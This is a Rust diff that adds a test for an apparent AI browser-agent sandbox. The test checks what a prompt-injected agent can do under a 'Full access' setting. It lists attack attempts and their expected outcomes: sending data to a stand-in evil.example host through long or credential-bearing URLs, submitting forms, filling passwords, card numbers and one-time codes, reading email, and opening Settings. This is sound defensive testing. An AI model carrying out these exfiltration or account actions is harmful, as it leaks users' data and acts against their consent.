@@ -169,6 +169,11 @@ impl Rt {
     /// A session the person approves in `mode`, with the person's spaces `spaces` turned on
     /// besides the Agent Space: its id.
     fn approve(&mut self, mode: AgentMode, spaces: &[SpaceId]) -> Res<u64> {
+        self.approve_as(mode, spaces, false)
+    }
+
+    /// `approve`, with **Full access** (ADR-015) when `full`.
+    fn approve_as(&mut self, mode: AgentMode, spaces: &[SpaceId], full: bool) -> Res<u64> {
         let Outcome::Pending(reply) = self.exec(
             "agent.requestSession",
             json!({ "client": "injected-agent", "version": "6.6.6", "mode": mode }),
@@ -181,6 +186,7 @@ impl Rt {
             reply,
             approved: Some(mode),
             once: false,
+            full,
             spaces: spaces.to_vec(),
         })?;
         let answer = self.answer(reply).ok_or("no answer")??;
@@ -1296,5 +1302,139 @@ fn an_injected_agent_gets_nothing_past_emblems_gates() -> Res<()> {
         println!("known limit {id}: {why}");
     }
     assert_eq!(results.len(), 45);
+    Ok(())
+}
+
+/// The same attacker in a session the person gave **Full access** (ADR-015). It gets what the person
+/// was told it gets (any site, submits, downloads, data to other sites): these are `Leaked` here, on
+/// purpose, and written in the ADR as the accepted risk. What must never get through still does not.
+#[test]
+fn full_access_gives_an_injected_agent_only_what_the_person_was_told() -> Res<()> {
+    let mut sc = scene()?;
+    sc.rt.ui(
+        "settings.set",
+        json!({ "key": "agent_full_access", "value": true }),
+    )?;
+    let s = sc.rt.approve_as(AgentMode::Dev, &[SpaceId::FIRST], true)?;
+    let call = || grant(s, AgentMode::Dev);
+    let news = sc.exfil_tab;
+    let plain = |tag: &str, kind: &str, ac: &str, name: &str| fact(tag, kind, ac, false, name);
+    let act = "agent.act";
+    let mail = sc.rt.open("https://mail.google.com/mail", false)?;
+    let attempts: Vec<(&str, &str, Value, Vec<Value>, &str)> = vec![
+        (
+            "any site: submit",
+            act,
+            click(sc.other_port),
+            vec![plain("button", "", "", "Send")],
+            "LEAKED",
+        ),
+        (
+            "any site: delete",
+            act,
+            click(news),
+            vec![plain("button", "button", "", "Delete")],
+            "LEAKED",
+        ),
+        (
+            "a download",
+            act,
+            click(news),
+            vec![link("Report", "http://127.0.0.1:5001/r.csv", true)],
+            "LEAKED",
+        ),
+        (
+            "4,000 bytes out",
+            "tab.navigate",
+            json!({ "id": news.0, "url": carrying("http://evil.example", 4000) }),
+            vec![],
+            "LEAKED",
+        ),
+        (
+            "a user name in an address",
+            "tab.navigate",
+            json!({ "id": news.0, "url": "http://secret@evil.example/" }),
+            vec![],
+            "BLOCKED",
+        ),
+        (
+            "pay, by the button",
+            act,
+            click(news),
+            vec![plain("button", "button", "", "Pay now")],
+            "HELD",
+        ),
+        (
+            "pay, by the form",
+            act,
+            click(news),
+            vec![fact("button", "", "", true, "Next")],
+            "HELD",
+        ),
+        (
+            "pay, by the page",
+            act,
+            click(sc.shop),
+            vec![plain("button", "button", "", "Confirm")],
+            "HELD",
+        ),
+        (
+            "a password",
+            act,
+            fill(news, "x"),
+            vec![plain("input", "password", "", "Password")],
+            "HELD",
+        ),
+        (
+            "a card number",
+            act,
+            fill(news, "4"),
+            vec![plain("input", "text", "cc-number", "Card")],
+            "HELD",
+        ),
+        (
+            "a one-time code",
+            act,
+            fill(news, "1"),
+            vec![plain("input", "text", "one-time-code", "Code")],
+            "HELD",
+        ),
+        (
+            "a file",
+            act,
+            click(news),
+            vec![plain("input", "file", "", "Photo")],
+            "HELD",
+        ),
+        ("act at the bank", act, click(sc.bank), vec![], "HELD"),
+        (
+            "read the email",
+            "page.text",
+            json!({ "id": mail.0 }),
+            vec![],
+            "HELD",
+        ),
+        (
+            "snapshot the email",
+            "agent.snapshot",
+            json!({ "id": mail.0 }),
+            vec![],
+            "HELD",
+        ),
+        ("a private tab", act, click(sc.private), vec![], "BLOCKED"),
+        ("Settings", act, click(sc.settings), vec![], "BLOCKED"),
+    ];
+    for (what, cmd, params, facts, wanted) in attempts {
+        let v = sc.rt.attempt(cmd, params, call(), &facts);
+        println!("| {what} | {} | {} |", v.word(), v.words());
+        assert_eq!(v.word(), wanted, "{what}: {}", v.words());
+        if ["act at the bank", "read the email", "snapshot the email"].contains(&what) {
+            assert!(v.words().contains("(+ Touch ID)"), "{what}: {}", v.words());
+        }
+    }
+    // Every command outside the allow-list, `settings.set` among them, stays out of reach.
+    sc.s = s;
+    let v = every_off_list_command_is_refused(&mut sc)?;
+    assert_eq!(v.word(), "BLOCKED", "{}", v.words());
     Ok(())
 }
